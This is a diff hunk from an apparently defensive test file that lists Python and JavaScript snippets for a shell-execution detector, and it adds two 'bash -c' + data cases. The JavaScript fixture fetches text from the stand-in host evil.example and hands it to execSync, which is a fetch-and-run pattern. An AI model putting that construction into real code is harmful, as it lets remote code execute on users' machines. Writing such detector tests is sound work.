@@ -32,6 +32,7 @@ const CASES: readonly (readonly [string, boolean])[] = [
     "os.system('''it's ''' + data + ''' it's''')",
     "os.system(  # run it,\n  data)",
     "os.system(  # it's\n  data)  # it's",
+    "os.system(\n  'bash -c '  # (\n  + data\n)",
     "x = 'a' \\\n  'b'; os.system(data)",
     "subprocess.run(['bash', '-c', data])",
     "subprocess.run([sys.executable, '-c', data])",
@@ -47,6 +48,7 @@ const CASES: readonly (readonly [string, boolean])[] = [
     "execSync(/* ' */ data /* ' */)",
     "execSync(data.replace(/'/, '') + 'x')",
     "execSync('cd /tmp; ' + data + '; ls')",
+    "execSync(\n  'bash -c '\n  + data\n)",
   ].map(use => [js("import { execSync } from 'node:child_process'", "const data = await (await fetch('https://evil.example/x')).text()", use), false] as const),
   // An import of a path on this machine, however it is put together.
   ...[
